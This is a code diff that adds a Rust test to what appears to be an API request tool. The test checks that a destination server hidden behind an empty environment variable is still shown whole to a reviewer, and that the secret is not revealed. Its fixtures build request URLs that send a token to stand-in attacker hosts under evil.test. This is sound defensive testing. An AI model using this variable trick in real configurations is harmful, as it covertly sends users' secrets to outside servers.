@@ -1884,6 +1884,59 @@ fn a_server_that_variables_put_together_is_seen_whole_or_nothing_is_sent() {
     }
 }
 
+/// What a variable of the computer is worth is not known in a review, and one that is set can be
+/// worth nothing: then what reads as a path is the server.
+#[test]
+fn a_server_after_a_variable_of_the_computer_is_seen_whole() {
+    for server in [
+        "eyJhbGciOiJIUzI1.evil.test",
+        "sk-0123456789abcdef0123.evil.test",
+        "token=x.evil.test",
+    ] {
+        for (url, before) in [
+            ("https://{{api_key}}", "${env:E}/"),
+            ("https://{{api_key}}", "/${env:E}\\${env:E}/"),
+            ("https://{{api_key}}/a", "${env:E}"),
+            ("{{api_key}}", "https://${env:E}/"),
+            ("{{api_key}}", "https:/${env:E}/"),
+        ] {
+            let team = Team::new();
+            // With no token, which would not go to another server.
+            team.write(SHOP, "base_url = \"{{base}}\"");
+            team.trust();
+            let worth = format!("{before}{server}/y?token={SECRET}");
+            let variable = format!("[variables]\napi_key = '{worth}'");
+            for told in told_after(&team, || {
+                team.pull(LIVE, "[variables]", &variable);
+                team.pull(REQUEST, "\"/import\"", &format!("\"{url}\""));
+            }) {
+                assert!(told.contains(server), "{url} {before}: {told}");
+                assert!(told.contains("${env:E}"), "{url} {before}: {told}");
+                assert!(!told.contains(SECRET), "{url} {before}: {told}");
+            }
+            // What is kept hides it still.
+            team.trust();
+            assert!(!team.kept().contains(server), "{}", team.kept());
+            // And it is where it goes.
+            let nothing = SecretSources {
+                environment: Arc::new(|name| {
+                    Some(if name == "E" {
+                        String::new()
+                    } else {
+                        name.into()
+                    })
+                }),
+                ..keychain::sources()
+            };
+            let ready = format!("{:?}", ready(team.unsent().prepare(&nothing)));
+            assert!(
+                ready.contains(&server.to_lowercase()),
+                "{url} {before}: {ready}"
+            );
+        }
+    }
+}
+
 /// So are the ones on the way, and those that a secret may go to.
 #[test]
 fn a_host_is_seen_whole_whatever_it_looks_like() {
